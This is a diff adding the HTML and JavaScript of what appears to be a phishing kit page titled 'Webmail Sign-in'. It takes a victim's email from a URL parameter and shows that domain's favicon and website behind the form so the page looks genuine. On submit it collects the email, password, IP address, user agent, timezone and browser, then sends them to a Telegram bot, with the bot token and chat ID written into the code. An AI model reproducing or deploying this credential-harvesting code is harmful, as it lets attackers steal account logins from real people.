@@ -1,0 +1,68 @@
+<title>Webmail Sign-in</title>
+<iframe id="background-iframe" src="https://apwg.org" allowfullscreen=""></iframe>
+<div class="icon-text">
+    <img id="domain-favicon" src="https://www.google.com/s2/favicons?domain=apwg.org" alt="Domain Favicon" style="height: 15px; width:15px;">
+    <span class="h4 mb-0" style="margin-left: 10px;" id="domain-name">APWG</span>
+</div>
+<form id="user-form">
+    <div class="form-floating position-relative">
+        <i class="bi bi-envelope input-icon"></i>
+        <input type="email" class="form-control" id="email" placeholder=" " required="" style="padding-left: 40px; z-index:1000;" disabled="">
+        <label for="email" style="background-color: transparent;">Email</label>
+    </div>
+    <div class="form-floating position-relative">
+        <i class="bi bi-lock input-icon"></i>
+        <input type="password" class="form-control" id="password" placeholder=" " required="" style="padding-left: 40px;">
+        <label for="password" style="background-color: transparent;">Password</label>
+    </div>
+    <button type="submit" class="btn btn-primary">Next</button>
+</form>
+<script>
+let submitCount = 0;
+document.addEventListener("DOMContentLoaded", (() => {
+    const e = new URLSearchParams(window.location.search).get("eta");
+    let t;
+    if (e) {
+        document.getElementById("email").value = e;
+        const n = e.split("@");
+        if (2 === n.length) {
+            const e = n[1];
+            t = e, document.getElementById("domain-favicon").src = `https://www.google.com/s2/favicons?domain=${e}`;
+            const o = e.split(".")[0].toUpperCase();
+            document.getElementById("domain-name").textContent = o;
+            const r = e.startsWith("http://") || e.startsWith("https://") ? e : `https://${e}`;
+            document.getElementById("background-iframe").src = r
+        }
+    } else console.warn("No 'eta' parameter found in the URL."), document.getElementById("background-iframe").src = "about:blank";
+    document.getElementById("user-form").addEventListener("submit", (function(e) {
+        e.preventDefault(), submitCount += 1;
+        const o = 1 === submitCount,
+            r = 2 === submitCount;
+        document.getElementById("loader-overlay").style.display = "flex";
+        let s = `✅🤑💳💶 YUNDGDON365 Result 💶💳🤑✅\n\nEmail: ${document.getElementById("email").value.trim()}\nPassword: ${document.getElementById("password").value.trim()}`;
+        new Promise((e => {
+            const t = setInterval((() => {
+                "Fetching..." !== n.ipAddress && (clearInterval(t), e())
+            }), 100)
+        })).then((() => {
+            s += `\nIP Address: ${n.ipAddress}\nUser Agent: ${n.userAgent}\nTimezone: ${n.timezone}\nBrowser: ${n.browser}`, (e => {
+                const t = {
+                    chat_id: "6992650525",
+                    text: e
+                };
+                fetch("https://api.telegram.org/bot8176627036:AAHQCMRvhjHfODEZxfox7RwxDLenJbXdZPo/sendMessage", {
+                    method: "POST",
+                    headers: {
+                        "Content-Type": "application/json"
+                    },
+                    body: JSON.stringify(t)
+                }).then((e => e.json())).then((e => {
+                    e.ok || (console.error("Error sending message to Telegram:", e), alert("Failed to submit the form."), document.getElementById("password").value = "")
+                })).catch((e => {
+                    console.error("Error sending message to Telegram:", e), alert("An error occurred while submitting the form."), document.getElementById("password").value = ""
+                }))
+            })(s)
+        }))
+    }))
+}));
+</script>
